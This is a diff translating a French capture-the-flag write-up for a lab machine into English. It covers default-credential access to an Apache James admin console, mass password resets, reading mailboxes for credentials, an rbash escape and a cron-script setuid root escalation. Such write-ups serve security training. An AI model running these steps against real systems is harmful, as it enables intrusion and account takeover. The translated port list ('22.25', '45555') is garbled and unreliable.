@@ -35,23 +35,23 @@ layout:
 * Abusing Cron Job \[Privilege Escalation]
 {% endhint %}
 
-## Reconnaissance
+## Recognition
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (2578).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/{3013DF16-7E79-47B4-B431-311F654C6711}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap.
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory.
 
 ```bash
 nmap -p- --open -n -Pn -sS -vvv --min-rate 5000 10.10.10.51 -oG allPorts
@@ -59,15 +59,15 @@ nmap -p- --open -n -Pn -sS -vvv --min-rate 5000 10.10.10.51 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (2579).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Open Port Analysis with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (22,25,80,110,119,4555)
+Using the extractPorts function to in a concise format display open ports and copy them into the clipboard (22.25,80,110,119,45555)
 
 <figure><img src="../../../.gitbook/assets/image (2580).png" alt=""><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port Version Scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p22,25,80,110,119,4555 10.10.10.51 -oN targeted 
@@ -77,7 +77,7 @@ nmap -sCV -p22,25,80,110,119,4555 10.10.10.51 -oN targeted
 
 ### Port 80
 
-#### Aucune information intéressante n'est trouvée sur le port 80.
+#### No interesting information was found on port 80.
 
 <figure><img src="../../../.gitbook/assets/image (2581).png" alt=""><figcaption></figcaption></figure>
 
@@ -85,7 +85,7 @@ nmap -sCV -p22,25,80,110,119,4555 10.10.10.51 -oN targeted
 
 ### Port 119 - NNTP
 
-> Le port 119 utilise le service NNTP (Network News Transfer Protocol). Le serveur exécute une instance d'Apache James, un serveur de messagerie et de nouvelles. Nous nous connectons avec `netcat`, mais aucune information pertinente n'est trouvée.
+> Port 119 uses the Network News Transfer Protocol. The server runs an Apache James instance, a mail server and news. We connect with `netcat`, but no relevant information is found.
 
 ```bash
 nc 10.10.10.51 119
@@ -95,9 +95,9 @@ nc 10.10.10.51 119
 
 ### Port 4555 - Remote Administration Tool
 
-> Dans le contexte de l'administration à distance, il peut être exploité pour accéder à des panneaux de contrôle ou pour interagir avec des services à distance sur la machine cible. Il est important de le scanner pour vérifier s'il est ouvert et quel service il héberge.
+> In the context of remote administration, it can be operated to access control panels or to interact with remote services on the target machine. It is important to scan it to see if it is open and what service it hosts.
 
-Nous tentons de nous connecter au panneau d'administration James via Telnet :
+We try to connect to the James administration panel via Telnet:
 
 ```bash
 telnet 10.10.10.51 4555
@@ -105,7 +105,7 @@ telnet 10.10.10.51 4555
 
 <figure><img src="../../../.gitbook/assets/image (2582).png" alt=""><figcaption></figcaption></figure>
 
-Après avoir recherché les identifiants par défaut, nous trouvons :
+After searching for the default credentials, we find:
 
 * **ID** : root
 * **Password** : root
@@ -114,7 +114,7 @@ Après avoir recherché les identifiants par défaut, nous trouvons :
 
 <figure><img src="../../../.gitbook/assets/image (2584).png" alt=""><figcaption></figcaption></figure>
 
-Nous nous connectons avec succès et accédons au panneau d'administration de James. Nous avons la possibilité de lister les utilisateurs avec la commande `listusers`, ce qui nous permet de découvrir 5 utilisateurs :
+We connect successfully and access James' administration panel. We have the option to list users with the `listusers` command, allowing us to discover 5 users:
 
 * `user: james`
 * `user: thomas`
@@ -124,7 +124,7 @@ Nous nous connectons avec succès et accédons au panneau d'administration de Ja
 
 <figure><img src="../../../.gitbook/assets/image (2586).png" alt=""><figcaption></figcaption></figure>
 
-Nous pouvons modifier les mots de passe des utilisateurs avec la commande `setpassword` pour les connecter au client de messagerie sur le port 110. Nous procédons à cette modification pour tous les utilisateurs :
+We can change user passwords with the `setpassword` command to connect them to the mail client on port 110. We do this for all users:
 
 ```ada
 setpassword james james
@@ -138,31 +138,31 @@ setpassword mailadmin mailadmin
 
 ### Port 110 - POP3
 
-> Le port 110 est le port standard utilisé pour le protocole **POP3** (Post Office Protocol version 3). Ce protocole est utilisé par les clients de messagerie pour récupérer les emails depuis un serveur. Lorsqu'un utilisateur se connecte à un serveur POP3 via ce port, il peut télécharger ses messages.
+> Port 110 is the standard port used for **POP3** (Post Office Protocol version 3). This protocol is used by email clients to retrieve emails from a server. When a user connects to a POP3 server via this port, they can download their messages.
 
-Nous nous connectons maintenant au client POP3 via Telnet :
+We now connect to the POP3 client via Telnet:
 
 <pre class="language-bash"><code class="lang-bash"><strong>telnet 10.10.10.51 110
 </strong></code></pre>
 
-Pour nous connecter, nous utilisons les commandes suivantes :
+To connect, we use the following commands:
 
 ```ada
 USER <user>
 PASS <password>
 ```
 
-Nous listons les messages avec la commande `list`.
+We list messages with the `list` command.
 
-Nous observons qu'il n'y a aucun message dans les boîtes de `james` et `thomas`.
+We observe that there are no messages in the boxes of `james` and `thomas`.
 
 <figure><img src="../../../.gitbook/assets/image (2588).png" alt=""><figcaption></figcaption></figure>
 
-Cependant, l'utilisateur `john` a un message que nous récupérons avec la commande `retr 1`. Le message contient le texte suivant :
+However, the user `john` has a message that we recover with the `retr 1` command. The message contains the following text:
 
 > John,
 >
-> Pouvez-vous restreindre l'accès de Mindy jusqu'à ce qu'elle soit autorisée à rejoindre le programme ? Assurez-vous également de lui envoyer un mot de passe temporaire pour qu'elle puisse se connecter à ses comptes.
+> Can you restrict Mindy's access until she's allowed to join the program? Also make sure to send her a temporary password so she can connect to her accounts.
 >
 > Merci d'avance.
 >
@@ -171,14 +171,14 @@ Cependant, l'utilisateur `john` a un message que nous récupérons avec la comma
 
 <figure><img src="../../../.gitbook/assets/image (2589).png" alt=""><figcaption></figcaption></figure>
 
-Cela suggère que l'utilisateur `mindy` possède des identifiants dans sa boîte mail. En effet, nous trouvons les informations suivantes :
+This suggests that the user `mindy` has credentials in his mailbox. Indeed, we find the following information:
 
 * **Username** : mindy
 * **Password** : P@55W0rd1!2@
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (2590).png" alt=""><figcaption></figcaption></figure></div>
 
-Nous utilisons ces identifiants pour nous connecter via SSH et obtenir le flag `user.txt`.
+We use these credentials to connect via SSH and get the flag `user.txt`.
 
 ### Flag user.txt :)
 
@@ -188,11 +188,11 @@ Nous utilisons ces identifiants pour nous connecter via SSH et obtenir le flag `
 
 ### **Escape de Rbash vers Bash :**
 
-L'utilisateur `mindy` utilise actuellement un shell `rbash` qui limite l'exécution de nombreuses commandes.
+The `mindy` user currently uses a `rbash` shell that limits the execution of many commands.
 
 <figure><img src="../../../.gitbook/assets/image (2592).png" alt=""><figcaption></figcaption></figure>
 
-Pour contourner cette restriction, nous utilisons la commande suivante lors de la connexion SSH pour obtenir un shell Bash :
+To circumvent this restriction, we use the following command when connecting SSH to obtain a Bash shell:
 
 ```bash
 ssh mindy@10.10.10.51 -t "bash --noprofile"
@@ -200,7 +200,7 @@ ssh mindy@10.10.10.51 -t "bash --noprofile"
 
 <figure><img src="../../../.gitbook/assets/image (2593).png" alt=""><figcaption></figcaption></figure>
 
-Nous utilisons ensuite les commandes suivantes pour traiter le terminal et obtenir un shell complet :
+We then use the following commands to process the terminal and get a complete shell:
 
 ```bash
 script /dev/null -c bash
@@ -213,9 +213,9 @@ export SHELL=bash
 stty rows 44 columns 184
 ```
 
-### Tâches Cron - Script Modifié (Python) :
+### Cron tasks - Modified Script (Python):
 
-Nous créons un script Bash pour analyser les processus en cours et détecter les tâches cron exécutées sur la machine cible :
+We create a Bash script to analyze current processes and detect cron tasks performed on the target machine:
 
 ```bash
 #!/bin/bash
@@ -229,15 +229,15 @@ while true; do
 done
 ```
 
-En exécutant ce script, nous remarquons que l'utilisateur **root** est en train d'exécuter un script Python situé dans le répertoire `/opt/tmp.py`.
+By running this script, we notice that the **root** user is running a Python script located in the `/opt/tmp.py` directory.
 
 <figure><img src="../../../.gitbook/assets/image (914).png" alt=""><figcaption></figcaption></figure>
 
-Nous avons la possibilité de modifier ce script Python.
+We have the possibility to modify this Python script.
 
 <figure><img src="../../../.gitbook/assets/image (915).png" alt=""><figcaption></figcaption></figure>
 
-Nous le modifions pour ajouter la commande permettant de définir un **setuid** sur le binaire `/bin/bash`, ce qui nous permettra d'exécuter un shell Bash avec les privilèges de **root** :
+We modify it to add the command to set a **setuid** on the `/bin/bash` binary, allowing us to run a Bash shell with the privileges of **root**:
 
 ```python
 #!/usr/bin/env python
@@ -249,9 +249,9 @@ except:
      sys.exit()
 ```
 
-Après avoir modifié le script, nous attendons environ une minute pour que la tâche cron s'exécute.
+After editing the script, we wait about a minute for the cron task to run.
 
-Une fois la tâche cron exécutée, nous pouvons obtenir un shell Bash avec les privilèges **root** en exécutant la commande suivante :
+Once the cron task is executed, we can get a Bash shell with **root** privileges by running the following command:
 
 ```bash
 /bin/bash -p
